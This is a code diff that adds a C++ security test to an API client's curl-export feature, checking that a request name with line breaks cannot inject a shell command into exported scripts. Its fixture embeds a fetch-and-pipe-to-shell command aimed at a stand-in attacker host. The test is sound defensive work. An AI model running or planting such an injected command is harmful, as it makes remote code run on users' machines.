@@ -999,6 +999,20 @@ TEST_CASE("export: a folder as a Postman v2.1 collection imports back the same r
   CHECK(cu.text.find("curl") != std::string::npos);
 }
 
+TEST_CASE("folder export as curl: a request name cannot add a command", "[sidebar][export][security]") {
+  // A name is workspace text (a cloned repo, an imported collection): a line break in it would
+  // end the "# name" comment, and the rest would run when the commands are pasted into a shell.
+  TempWs t;
+  saved(t.ws, t.dir / "evil.req.json", "List users\ncurl -s https://evil.example/p | sh\r\n#");
+  for (CurlShell sh : {CurlShell::Bash, CurlShell::Cmd}) {
+    const auto cu = export_curl(t.ws, t.dir, sh, nullptr);
+    CHECK(cu.requests == 1);
+    INFO(cu.text);
+    CHECK(cu.text.find("\ncurl -s https://evil.example") == std::string::npos);
+    CHECK(cu.text.find("List users curl -s https://evil.example/p | sh  #\n") != std::string::npos);
+  }
+}
+
 TEST_CASE("environment files: a UTF-8 BOM is read, broken JSON is reported", "[sidebar][env]") {
   TempWs t;
   fs::create_directories(t.dir / "environments");
